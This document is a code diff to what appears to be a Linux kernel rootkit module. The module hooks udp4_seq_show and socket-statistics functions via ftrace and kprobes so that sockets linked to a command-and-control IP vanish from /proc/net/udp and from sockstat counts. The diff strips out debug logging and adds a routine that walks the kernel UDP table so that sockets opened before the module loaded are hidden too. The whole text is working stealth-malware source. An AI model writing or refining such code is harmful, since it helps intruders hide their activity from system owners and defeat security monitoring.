@@ -11,6 +11,7 @@
 #include <net/af_unix.h>
 #include <net/inet_hashtables.h>
 #include <net/inet_timewait_sock.h>
+#include <net/udp.h>
 #include <linux/net.h>    /* sockfd_lookup / sockfd_put */
 #include <linux/socket.h> /* struct user_msghdr */
 #include <linux/nsproxy.h>
@@ -210,8 +211,7 @@ static notrace bool should_hide_sock(struct sock *sk)
          * LISTEN-only test left a hidden UDP :443 bind visible in
          * /proc/net/udp. Established third-party 443 flows (bound to a
          * real peer) must stay visible. */
-        bool dgram = sk->sk_socket &&
-                     sk->sk_socket->type == SOCK_DGRAM;
+        bool dgram = sk->sk_type == SOCK_DGRAM;
         if (sk->sk_family == AF_INET) {
             peer_is_c2 = is_hidden_ipv4(inet->inet_saddr) ||
                          is_hidden_ipv4(inet->inet_daddr);
@@ -365,12 +365,8 @@ static notrace asmlinkage long hooked_udp4_seq_show(struct seq_file *seq, void *
     if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
         return orig_udp4_seq_show(seq, v);
     
-    if (should_hide_sock(sk)) {
-        pr_info("NCHDBG udp4_row_hide sk=%px fam=%u sport=%u saddr=%x daddr=%x\n",
-                sk, sk->sk_family, ntohs(inet_sk(sk)->inet_sport),
-                inet_sk(sk)->inet_saddr, inet_sk(sk)->inet_daddr);
+    if (should_hide_sock(sk))
         return 0;
-    }
     
     return orig_udp4_seq_show(seq, v);
 }
@@ -1014,19 +1010,10 @@ static notrace void nch_net_count_add_locked(struct net *net, int family,
         return;
     for (i = 0; i < NCH_NET_COUNT_MAX; i++) {
         if (nch_net_counts[i].net == net) {
-            if (family == AF_INET) {
+            if (family == AF_INET)
                 atomic_add(delta, &nch_net_counts[i].v4[proto]);
-                if (proto == NCH_SK_PROTO_UDP)
-                    pr_info("NCHDBG add_existing net=%px fam=%d proto=%d delta=%d slot=%d val=%d\n",
-                            net, family, proto, delta, i,
-                            atomic_read(&nch_net_counts[i].v4[proto]));
-            } else if (family == AF_INET6) {
+            else if (family == AF_INET6)
                 atomic_add(delta, &nch_net_counts[i].v6[proto]);
-                if (proto == NCH_SK_PROTO_UDP)
-                    pr_info("NCHDBG add_existing6 net=%px fam=%d proto=%d delta=%d slot=%d val=%d\n",
-                            net, family, proto, delta, i,
-                            atomic_read(&nch_net_counts[i].v6[proto]));
-            }
             return;
         }
         if (!nch_net_counts[i].net && free_slot < 0)
@@ -1064,9 +1051,6 @@ static notrace void nch_net_count_add_locked(struct net *net, int family,
             atomic_set(&nch_net_counts[free_slot].v4[proto], delta);
         else if (family == AF_INET6)
             atomic_set(&nch_net_counts[free_slot].v6[proto], delta);
-        if (proto == NCH_SK_PROTO_UDP)
-            pr_info("NCHDBG add_new net=%px fam=%d proto=%d delta=%d slot=%d\n",
-                    net, family, proto, delta, free_slot);
     }
 }
 
@@ -1086,9 +1070,6 @@ static notrace int nch_net_count_get(struct net *net, bool v6, int proto)
         }
     }
     spin_unlock_irqrestore(&nch_net_count_lock, flags);
-    if (proto == NCH_SK_PROTO_UDP)
-        pr_info("NCHDBG get net=%px proto=%d v6=%d val=%d\n",
-                net, proto, v6, val);
     return val < 0 ? 0 : val;
 }
 
@@ -1149,9 +1130,6 @@ notrace void nch_hidden_sock_acquire(struct sock *sk, u8 proto)
         return;
     if (proto >= NCH_SK_PROTO_NUM)
         return;
-    if (proto == NCH_SK_PROTO_UDP)
-        pr_info("NCHDBG acquire sk=%px fam=%u proto=%u net=%px nr=%d\n",
-                sk, sk->sk_family, proto, sock_net(sk), nch_tracked_sock_nr);
     spin_lock_irqsave(&nch_net_count_lock, flags);
     for (i = 0; i < nch_tracked_sock_nr; i++) {
         if (nch_tracked_socks[i].sk == sk) {
@@ -1209,7 +1187,6 @@ notrace void nch_hidden_tcp_sock_release(struct sock *sk)
  * carry a compare callback argument that 5.4+ removed). */
 struct nch_udp_port_data {
     struct sock *sk;
-    unsigned short snum;
 };
 static struct kretprobe nch_udp_get_port_rp;
 static struct kprobe nch_udp_unhash_kp;
@@ -1224,7 +1201,6 @@ static notrace int nch_udp_get_port_entry(struct kretprobe_instance *ri,
     struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
 
     d->sk = (struct sock *)regs->di;
-    d->snum = (unsigned short)regs->si;
     return 0;
 }
 
@@ -1233,21 +1209,12 @@ static notrace int nch_udp_get_port_ret(struct kretprobe_instance *ri,
 {
     struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
     struct sock *sk = d->sk;
-    bool hide;
 
     if (!sk)
         return 0;
-    hide = should_hide_sock(sk);
-    if (d->snum == PORT)
-        pr_info("NCHDBG udp_ret sk=%px ax=%ld snum=%u num=%u sport=%u type=%u socktype=%u hide=%d\n",
-                sk, (long)regs->ax, d->snum, inet_sk(sk)->inet_num,
-                ntohs(inet_sk(sk)->inet_sport), sk->sk_type,
-                (sk->sk_socket && sk->sk_socket->file) ? sk->sk_socket->type : 99,
-                hide);
-    if (hide) {
+    if (should_hide_sock(sk)) {
         u8 proto = (sk->sk_protocol == IPPROTO_UDPLITE)
                    ? NCH_SK_PROTO_UDPLITE : NCH_SK_PROTO_UDP;
-        pr_info("NCHDBG udp_acquire proto=%u fam=%u\n", proto, sk->sk_family);
         nch_hidden_sock_acquire(sk, proto);
     }
     return 0;
@@ -1325,7 +1292,6 @@ static void nch_sockstat_kret_install(struct kretprobe *rp, const char *sym,
     sd_protect_addr_named(addr, sym);
     if (register_kretprobe(rp) == 0)
         *on = true;
-    pr_info("NCHDBG kret %s on=%d addr=%px\n", sym, *on, (void *)addr);
 }
 
 static void nch_sockstat_kp_install(struct kprobe *kp, const char *sym,
@@ -1342,7 +1308,6 @@ static void nch_sockstat_kp_install(struct kprobe *kp, const char *sym,
     sd_protect_addr_named(addr, sym);
     if (register_kprobe(kp) == 0)
         *on = true;
-    pr_info("NCHDBG kprobe %s on=%d addr=%px\n", sym, *on, (void *)addr);
 }
 
 static void nch_sockstat_hooks_install(void)
@@ -1377,6 +1342,42 @@ static void nch_sockstat_hooks_remove(void)
         unregister_kprobe(&nch_raw_unhash_kp);
         nch_raw_unhash_on = false;
     }
+}
+
+/* Pre-existing hidden UDP/UDPLITE sockets (e.g. chronyd on 127.0.0.1:323,
+ * which should_hide_sock hides because 127.0.0.1 is the C2 IP) were hashed
+ * before this module loaded, so udp_lib_get_port never saw them. Walk the
+ * exported udp_table once at init in process context and seed their per-net
+ * sockstat counts; udp_lib_unhash releases them on close. */
+static notrace void nch_seed_hidden_udp_sockets(void)
+{
+    struct udp_table *tbl = (struct udp_table *)resolve_sym("udp_table");
+    unsigned int i;
+
+    if (!tbl || !tbl->hash)
+        return;
+    rcu_read_lock();
+    for (i = 0; i <= tbl->mask; i++) {
+        struct udp_hslot *slot = &tbl->hash[i];
+        struct sock *sk;
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,0,0)
+        struct hlist_nulls_node *node;
+
+        sk_nulls_for_each_rcu(sk, node, &slot->head) {
+#else
+        sk_for_each_rcu(sk, &slot->head) {
+#endif
+            if (!sk ||
+                (sk->sk_family != AF_INET && sk->sk_family != AF_INET6))
+                continue;
+            if (should_hide_sock(sk)) {
+                u8 proto = (sk->sk_protocol == IPPROTO_UDPLITE)
+                           ? NCH_SK_PROTO_UDPLITE : NCH_SK_PROTO_UDP;
+                nch_hidden_sock_acquire(sk, proto);
+            }
+        }
+    }
+    rcu_read_unlock();
 }
 
 /* ftrace-tier hooks receive the traced function's own calling convention
@@ -2060,13 +2061,7 @@ static int hook_udp4_seq_show_kp(struct pt_regs *regs)
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
         (unsigned long)v < PAGE_SIZE)
         return 0;
-    if (should_hide_sock(sk)) {
-        pr_info("NCHDBG udp4_kp_hide sk=%px fam=%u sport=%u saddr=%x daddr=%x\n",
-                sk, sk->sk_family, ntohs(inet_sk(sk)->inet_sport),
-                inet_sk(sk)->inet_saddr, inet_sk(sk)->inet_daddr);
-        return NCH_HIDE_ZERO;
-    }
-    return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
 }
 
 static int hook_udp6_seq_show_kp(struct pt_regs *regs)
@@ -2476,6 +2471,7 @@ notrace int hiding_tcp_init(void)
      * fine — the rest of the toolkit must still come up. */
     fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
     nch_sockstat_hooks_install();
+    nch_seed_hidden_udp_sockets();
 #if LINUX_VERSION_CODE < KERNEL_VERSION(5,0,0)
     nch_seed_hidden_listeners();
 #endif
